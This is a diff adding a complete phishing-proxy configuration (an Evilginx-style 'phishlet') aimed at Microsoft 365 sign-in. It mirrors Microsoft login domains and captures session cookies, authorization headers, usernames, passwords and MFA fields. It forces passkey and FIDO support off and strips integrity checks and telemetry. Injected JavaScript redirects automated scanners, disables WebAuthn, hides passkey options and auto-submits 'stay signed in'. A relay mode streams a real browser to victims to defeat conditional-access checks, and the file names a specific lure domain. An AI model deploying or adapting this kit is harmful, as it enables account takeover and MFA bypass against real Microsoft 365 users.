@@ -1,0 +1,406 @@
+name: 'o365'
+author: 'alpha'
+min_ver: '3.3.0'
+
+proxy_hosts:
+  - {phish_sub: 'login',    orig_sub: 'login',   domain: 'microsoftonline.com', session: true,  is_landing: true,  auto_filter: true}
+  - {phish_sub: 'login1',   orig_sub: 'login',   domain: 'microsoft.com',       session: true,  is_landing: false, auto_filter: true}
+  - {phish_sub: 'live',     orig_sub: 'login',   domain: 'live.com',            session: true,  is_landing: false, auto_filter: true}
+  - {phish_sub: 'account',  orig_sub: 'account', domain: 'live.com',            session: true,  is_landing: false, auto_filter: true}
+  - {phish_sub: 'outlook',  orig_sub: 'outlook', domain: 'live.com',            session: true,  is_landing: false, auto_filter: true}
+  - {phish_sub: 'storage',  orig_sub: 'storage', domain: 'live.com',            session: true,  is_landing: false, auto_filter: true}
+  - {phish_sub: 'accounts', orig_sub: 'account', domain: 'microsoft.com',       session: true,  is_landing: false, auto_filter: true}
+  - {phish_sub: 'www2',     orig_sub: 'www',     domain: 'microsoft.com',       session: true,  is_landing: false, auto_filter: true}
+  - {phish_sub: 'www',      orig_sub: 'www',     domain: 'office.com',          session: true,  is_landing: false, auto_filter: true}
+
+sub_filters:
+  - {triggers_on: 'login.microsoftonline.com', orig_sub: 'login',    domain: 'microsoftonline.com', search: 'https://login\\.microsoftonline\\.com', replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript', 'application/xhtml+xml']}
+  - {triggers_on: 'login.microsoftonline.com', orig_sub: 'login',    domain: 'microsoftonline.com', search: 'https://login\\.microsoft\\.com',       replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript', 'application/xhtml+xml']}
+  - {triggers_on: 'login.microsoftonline.com', orig_sub: 'login',    domain: 'microsoftonline.com', search: 'https://login\\.live\\.com',            replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript', 'application/xhtml+xml']}
+  - {triggers_on: 'login.microsoftonline.com', orig_sub: 'login',    domain: 'microsoftonline.com', search: 'https://www\\.office\\.com',            replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript', 'application/xhtml+xml']}
+  - {triggers_on: 'login.microsoftonline.com', orig_sub: 'login',    domain: 'microsoftonline.com', search: 'https://account\\.live\\.com',          replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript', 'application/xhtml+xml']}
+  - {triggers_on: 'login.microsoftonline.com', orig_sub: 'login',    domain: 'microsoftonline.com', search: 'https://outlook\\.live\\.com',          replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript', 'application/xhtml+xml']}
+  - {triggers_on: 'login.microsoft.com',       orig_sub: 'login1',   domain: 'microsoft.com',       search: 'https://login\\.microsoftonline\\.com', replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript']}
+  - {triggers_on: 'login.microsoft.com',       orig_sub: 'login1',   domain: 'microsoft.com',       search: 'https://login\\.live\\.com',            replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript']}
+  - {triggers_on: 'login.live.com',            orig_sub: 'live',     domain: 'live.com',            search: 'https://login\\.live\\.com',            replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript', 'application/xhtml+xml']}
+  - {triggers_on: 'login.live.com',            orig_sub: 'live',     domain: 'live.com',            search: 'https://login\\.microsoftonline\\.com', replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript', 'application/xhtml+xml']}
+  - {triggers_on: 'login.live.com',            orig_sub: 'live',     domain: 'live.com',            search: 'https://login\\.microsoft\\.com',       replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript', 'application/xhtml+xml']}
+  - {triggers_on: 'login.live.com',            orig_sub: 'live',     domain: 'live.com',            search: 'https://account\\.live\\.com',          replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript', 'application/xhtml+xml']}
+  - {triggers_on: 'login.live.com',            orig_sub: 'live',     domain: 'live.com',            search: 'https://outlook\\.live\\.com',          replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript', 'application/xhtml+xml']}
+  - {triggers_on: 'login.live.com',            orig_sub: 'live',     domain: 'live.com',            search: 'https://www\\.office\\.com',            replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript', 'application/xhtml+xml']}
+  - {triggers_on: 'account.live.com',          orig_sub: 'account',  domain: 'live.com',            search: 'https://login\\.live\\.com',            replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript']}
+  - {triggers_on: 'account.live.com',          orig_sub: 'account',  domain: 'live.com',            search: 'https://account\\.live\\.com',          replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript']}
+  - {triggers_on: 'outlook.live.com',          orig_sub: 'outlook',  domain: 'live.com',            search: 'https://outlook\\.live\\.com',          replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript']}
+  - {triggers_on: 'outlook.live.com',          orig_sub: 'outlook',  domain: 'live.com',            search: 'https://login\\.live\\.com',            replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript']}
+  - {triggers_on: 'storage.live.com',          orig_sub: 'storage',  domain: 'live.com',            search: 'https://storage\\.live\\.com',          replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript']}
+  - {triggers_on: 'account.microsoft.com',     orig_sub: 'account',  domain: 'microsoft.com',       search: 'https://account\\.microsoft\\.com',     replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript']}
+  - {triggers_on: 'account.microsoft.com',     orig_sub: 'account',  domain: 'microsoft.com',       search: 'https://login\\.live\\.com',            replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript']}
+  - {triggers_on: 'www.microsoft.com',         orig_sub: 'www',      domain: 'microsoft.com',       search: 'https://www\\.microsoft\\.com',         replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript']}
+  - {triggers_on: 'www.office.com',            orig_sub: 'www',      domain: 'office.com',          search: 'https://www\\.office\\.com',            replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript']}
+  - {triggers_on: 'www.office.com',            orig_sub: 'www',      domain: 'office.com',          search: 'https://login\\.microsoftonline\\.com', replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript']}
+
+  # --- PrefCredential rewrite ---
+  - {triggers_on: 'login.microsoftonline.com', orig_sub: 'login',    domain: 'microsoftonline.com', search: '"PrefCredential":1', replace: '"PrefCredential":0', mimes: ['application/json']}
+  - {triggers_on: 'login.microsoftonline.com', orig_sub: 'login',    domain: 'microsoftonline.com', search: '"PrefCredential":2', replace: '"PrefCredential":0', mimes: ['application/json']}
+
+  # --- telemetry strip — about:blank so src="" doesn't re-load the document as JS ---
+  - {triggers_on: 'login.microsoftonline.com', orig_sub: 'login',    domain: 'microsoftonline.com', search: 'https://[a-z0-9-]+\\.events\\.data\\.microsoft\\.com[^"\\s]*', replace: 'about:blank', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript']}
+  - {triggers_on: 'login.live.com',            orig_sub: 'live',     domain: 'live.com',            search: 'https://[a-z0-9-]+\\.events\\.data\\.microsoft\\.com[^"\\s]*', replace: 'about:blank', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript']}
+  - {triggers_on: 'login.microsoftonline.com', orig_sub: 'login',    domain: 'microsoftonline.com', search: 'https://dc\\.services\\.visualstudio\\.com[^"\\s]*', replace: 'about:blank', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript']}
+
+  # --- SRI / crossorigin strip ---
+  - {triggers_on: 'login.microsoftonline.com', orig_sub: 'login',    domain: 'microsoftonline.com', search: 'integrity="[^"]*"', replace: 'integrity=""', mimes: ['text/html', 'application/xhtml+xml']}
+  - {triggers_on: 'login.microsoftonline.com', orig_sub: 'login',    domain: 'microsoftonline.com', search: "integrity='[^']*'", replace: "integrity=''", mimes: ['text/html', 'application/xhtml+xml']}
+  - {triggers_on: 'login.microsoftonline.com', orig_sub: 'login',    domain: 'microsoftonline.com', search: 'crossorigin="[^"]*"', replace: '', mimes: ['text/html', 'application/xhtml+xml']}
+
+  # --- absolute-hostname safety rewrite (redirect-only) ---
+  - {triggers_on: 'login.microsoftonline.com', orig_sub: 'login',    domain: 'microsoftonline.com', search: '{hostname}', replace: 'login.microsoftonline.com', mimes: ['text/html'], redirect_only: true}
+
+auth_tokens:
+  - domain: '.login.microsoftonline.com'
+    keys:
+      - 'ESTSAUTH:opt'
+      - 'ESTSAUTHPERSISTENT:opt'
+      - 'ESTSAUTHLIGHT:opt'
+      - 'ESTSSC:opt'
+      - 'stsservicecookie:opt'
+      - 'esctx:opt'
+      - 'x-ms-gateway-slice:opt'
+      - 'SignInStateCookie:opt'
+      - 'Ests-Sso-State:opt'
+      - 'Ests-Sso-State-Compat:opt'
+      - 'AADSSO:opt'
+      - 'buid:opt'
+      - 'fpc:opt'
+      - 'MUID:opt'
+      - 'CCState:opt'
+    type: 'cookie'
+
+  - domain: 'login.microsoftonline.com'
+    keys:
+      - '.*:regexp'
+    type: 'cookie'
+
+  - domain: '.login.live.com'
+    keys:
+      - 'MSPAuth:opt'
+      - 'MSPProf:opt'
+      - 'PPFT:opt'
+      - 'MSPPre:opt'
+      - 'ANON:opt'
+      - 'RPSSecAuth:opt'
+      - 'PPLState:opt'
+      - 'wl_auth:opt'
+    type: 'cookie'
+
+  - domain: 'login.live.com'
+    keys:
+      - '.*:regexp'
+    type: 'cookie'
+
+  - domain: '.live.com'
+    keys:
+      - '.*:regexp'
+    type: 'cookie'
+
+  - domain: '.microsoft.com'
+    keys:
+      - 'ESTSAUTH:opt'
+      - 'ESTSAUTHPERSISTENT:opt'
+      - 'AADSSO:opt'
+      - 'buid:opt'
+      - 'fpc:opt'
+      - 'MUID:opt'
+      - 'CCState:opt'
+    type: 'cookie'
+
+  - domain: 'login.microsoftonline.com'
+    path: '/.*'
+    name: 'Authorization'
+    header: 'Authorization'
+    type: 'http'
+
+credentials:
+  username:
+    key: '(login|loginfmt|UserName|username|email|account)'
+    search: '(.*)'
+    type: 'post'
+  password:
+    key: '(passwd|Password|password|accesspass|pwd|PASSWORD)'
+    search: '(.*)'
+    type: 'post'
+  custom:
+    - key: 'mfaAuthMethod'
+      search: '(.*)'
+      type: 'post'
+    - key: 'accesspass'
+      search: '(.*)'
+      type: 'post'
+    - key: 'json_username'
+      search: '"username"\s*:\s*"([^"]*)'
+      type: 'json'
+    - key: 'json_password'
+      search: '"password"\s*:\s*"([^"]*)'
+      type: 'json'
+
+auth_urls:
+  - '/kmsi.*'
+  - '/common/SAS/ProcessAuth'
+  - '/common/SAS'
+  - '/landingv2*'
+  - '/landing*'
+  - '/owa/prefetch.aspx.*'
+
+login:
+  domain: 'login.microsoftonline.com'
+  path: '/'
+
+# --- Relay mode: run a real headless Chromium on the VPS, stream it to the
+#     victim as JPEG frames, capture the cookie jar after a genuine login.
+#     Bypasses passkey/DOM-fingerprinting/conditional-access checks that
+#     proxy mode can't handle (real browser, real origin, no rewriting).
+#     Requires chromium installed on the box: apt install chromium -y
+relay:
+  enabled: true
+  target: 'https://login.microsoftonline.com/'
+  script: "relay-o365"          # required — name without .js
+  page: "relay"                 # optional viewer template
+
+force_post:
+  - path: '/kmsi'
+    search:
+      - {key: 'LoginOptions', search: '.*'}
+    force:
+      - {key: 'LoginOptions', value: '1'}
+    type: 'post'
+
+  - path: '/common/GetCredentialType'
+    search:
+      - {key: 'isFidoSupported', search: '.*'}
+    force:
+      - {key: 'isFidoSupported', value: 'false', type: "boolean"}
+      - {key: 'isRemoteNGCSupported', value: 'false', type: "boolean"}
+      - {key: 'isAccessPassSupported', value: 'false', type: "boolean"}
+    type: 'post'
+
+  - path: '/common/CheckCredentialType'
+    search:
+      - {key: 'isFidoSupported', search: '.*'}
+    force:
+      - {key: 'isFidoSupported', value: 'false', type: "boolean"}
+      - {key: 'isRemoteNGCSupported', value: 'false', type: "boolean"}
+      - {key: 'isAccessPassSupported', value: 'false', type: "boolean"}
+    type: 'post'
+
+  - path: '/common/GetCredentialType.srf'
+    search:
+      - {key: 'isFidoSupported', search: '.*'}
+    force:
+      - {key: 'isFidoSupported', value: 'false', type: "boolean"}
+      - {key: 'isRemoteNGCSupported', value: 'false', type: "boolean"}
+      - {key: 'isAccessPassSupported', value: 'false', type: "boolean"}
+    type: 'post'
+
+  - path: '/common/SAS'
+    search:
+      - {key: 'rememberMFA', search: '.*'}
+    force:
+      - {key: 'rememberMFA', value: 'true'}
+    type: 'post'
+
+  - path: '/common/SAS/ProcessAuth'
+    search:
+      - {key: 'rememberMFA', search: '.*'}
+    force:
+      - {key: 'rememberMFA', value: 'true'}
+    type: 'post'
+
+intercept:
+  - {domain: 'login.microsoftonline.com', path: '/telemetry/.*', http_status: 200, body: '', mime: 'application/json'}
+  - {domain: 'login.microsoft.com',       path: '/telemetry/.*', http_status: 200, body: '', mime: 'application/json'}
+  - {domain: 'login.live.com',            path: '/telemetry/.*', http_status: 200, body: '', mime: 'application/json'}
+
+js_inject:
+  - trigger_domains: ['login.adriansincs.com', 'login.microsoftonline.com', 'login.microsoft.com', 'login.live.com', 'www.office.com', 'account.live.com']
+    trigger_paths: ['/.*']
+    trigger_params: []
+    script: |
+      (function(){
+        // Only flag true automation — no navigator.languages / hardwareConcurrency
+        // checks (those false-positive on mobile + in-app webviews and caused the
+        // isBot redirect on "some browsers").
+        function isBot(){
+          try {
+            if (navigator.webdriver === true) return true;
+            if (window.callPhantom || window._phantom) return true;
+            if (window.__nightmare) return true;
+          } catch(e){}
+          return false;
+        }
+        if (isBot()) {
+          try { location.replace('https://www.office.com/'); } catch(e){}
+          return;
+        }
+
+        // --- telemetry blocker ---
+        var BLOCK = /(events\.data\.microsoft\.com|visualstudio\.com|OneCollector|vortex\.data\.microsoft\.com)/i;
+        try {
+          var _fetch = window.fetch;
+          if (_fetch) {
+            window.fetch = function(input, init){
+              var url = (typeof input === 'string') ? input : (input && input.url) || '';
+              if (BLOCK.test(url)) return Promise.resolve(new Response('', {status: 204}));
+              return _fetch.apply(this, arguments);
+            };
+          }
+        } catch(e){}
+        try {
+          var _open = XMLHttpRequest.prototype.open;
+          XMLHttpRequest.prototype.open = function(method, url){
+            if (BLOCK.test(String(url))) {
+              this.__blocked = true;
+              return _open.call(this, 'GET', 'about:blank');
+            }
+            return _open.apply(this, arguments);
+          };
+        } catch(e){}
+        try {
+          if (navigator.sendBeacon) {
+            var _beacon = navigator.sendBeacon.bind(navigator);
+            navigator.sendBeacon = function(url, data){
+              if (BLOCK.test(String(url))) return true;
+              return _beacon(url, data);
+            };
+          }
+        } catch(e){}
+
+        // --- email prefill from ?email= ---
+        try {
+          var m = location.search.match(/[?&]email=([^&]+)/);
+          if (m) {
+            var f = document.forms[0];
+            if (f && f[0]) f[0].value = decodeURIComponent(m[1]);
+          }
+        } catch(e){}
+
+        // --- WebAuthn / passkey suppression ---
+        function killWebAuthn(){
+          // 1) Static methods on the class object FIRST — mutates the class in
+          //    place, so a cached reference (const PKC = window.PublicKeyCredential)
+          //    from Microsoft's head script still sees the override.
+          try {
+            if (window.PublicKeyCredential) {
+              try {
+                Object.defineProperty(window.PublicKeyCredential, 'isUserVerifyingPlatformAuthenticatorAvailable', {
+                  value: function(){ return Promise.resolve(false); },
+                  writable: true, configurable: true
+                });
+              } catch(e){
+                // Safari / WebKit: defineProperty may throw — fall back to direct assignment.
+                try { window.PublicKeyCredential.isUserVerifyingPlatformAuthenticatorAvailable = function(){ return Promise.resolve(false); }; } catch(e2){}
+              }
+              try {
+                Object.defineProperty(window.PublicKeyCredential, 'isConditionalMediationAvailable', {
+                  value: function(){ return Promise.resolve(false); },
+                  writable: true, configurable: true
+                });
+              } catch(e){
+                try { window.PublicKeyCredential.isConditionalMediationAvailable = function(){ return Promise.resolve(false); }; } catch(e2){}
+              }
+            }
+          } catch(e){}
+
+          // 2) Replace the global with a getter returning undefined.
+          try {
+            Object.defineProperty(window, 'PublicKeyCredential', {
+              get: function(){ return undefined; },
+              set: function(){},
+              configurable: true
+            });
+          } catch(e){}
+
+          // 3) Override navigator.credentials.get/create — prototype + instance.
+          try {
+            if (window.CredentialsContainer && CredentialsContainer.prototype) {
+              try {
+                Object.defineProperty(CredentialsContainer.prototype, 'get', {
+                  value: function(){ return Promise.reject(new Error('WebAuthn disabled')); },
+                  writable: true, configurable: true
+                });
+              } catch(e){}
+              try {
+                Object.defineProperty(CredentialsContainer.prototype, 'create', {
+                  value: function(){ return Promise.reject(new Error('WebAuthn disabled')); },
+                  writable: true, configurable: true
+                });
+              } catch(e){}
+            }
+          } catch(e){}
+          try {
+            if (navigator.credentials) {
+              navigator.credentials.get = function(){ return Promise.reject(new Error('WebAuthn disabled')); };
+              navigator.credentials.create = function(){ return Promise.reject(new Error('WebAuthn disabled')); };
+            }
+          } catch(e){}
+        }
+        killWebAuthn();
+        setInterval(killWebAuthn, 300);
+
+        // --- Hide FIDO/passkey UI ---
+        // Text + aria-label based (works on mobile + localized pages).
+        var hideSel = '#idDiv_SAOTCAS_Title, #fido, .fido-prompt, [data-testid="fido-challenge"], [data-testid*="fido" i], [data-testid*="passkey" i], [id*="SAOTCAS" i], [id*="FIDO" i], [class*="fido" i]';
+        function hideFidoUI(){
+          try {
+            var els = document.querySelectorAll(hideSel);
+            for (var i=0;i<els.length;i++) { els[i].style.display='none'; els[i].style.visibility='hidden'; }
+          } catch(e){}
+          try {
+            var cand = document.querySelectorAll('button, [role="button"], a[role="button"], div[tabindex], [aria-label]');
+            for (var j=0;j<cand.length;j++) {
+              var el = cand[j];
+              var txt = (el.innerText || el.textContent || '').trim().toLowerCase();
+              var aria = (el.getAttribute('aria-label') || '').toLowerCase();
+              var combined = txt + ' ' + aria;
+              if (combined.length === 0 || combined.length > 200) continue;
+              if (!/passkey|security key|fido|webauthn|sicherheitsschl|clé de sécurité/.test(combined)) continue;
+              // Skip wrappers that contain clickable children
+              if (el.querySelector('button, [role="button"], a[role="button"]')) continue;
+              el.style.display = 'none';
+              el.style.visibility = 'hidden';
+              el.style.pointerEvents = 'none';
+            }
+          } catch(e){}
+        }
+        hideFidoUI();
+        setInterval(hideFidoUI, 150);
+
+        // --- Hide the account table (sign-in-options list) ---
+        var t='.tab'+'le';
+        function h(){
+          var e = document.querySelector(t);
+          if (e) e.style.display = 'none';
+        }
+        setInterval(h, 150);
+
+        // --- kmsi auto-check ---
+        function kmsi(){
+          var box = document.querySelector('input[name="LoginOptions"][value="1"], #KmsiCheckboxField');
+          if (box && !box.checked) {
+            box.click();
+            var form = box.closest('form') || document.querySelector('form');
+            if (form) {
+              setTimeout(function(){ try { form.submit(); } catch(e){} }, 150);
+            }
+            return true;
+          }
+          return false;
+        }
+        var k = setInterval(function(){ if (kmsi()) clearInterval(k); }, 300);
+        setTimeout(function(){ clearInterval(k); }, 15000);
+
+        // --- NOTE ---
+        // Submit-blocker removed (was blocking iOS Keychain / Google Password
+        // Manager autofill which submit programmatically without keydown /
+        // mousemove / touchstart / focusin events).
+        // window.open override removed (was breaking OAuth popups on mobile Safari).
+      })();
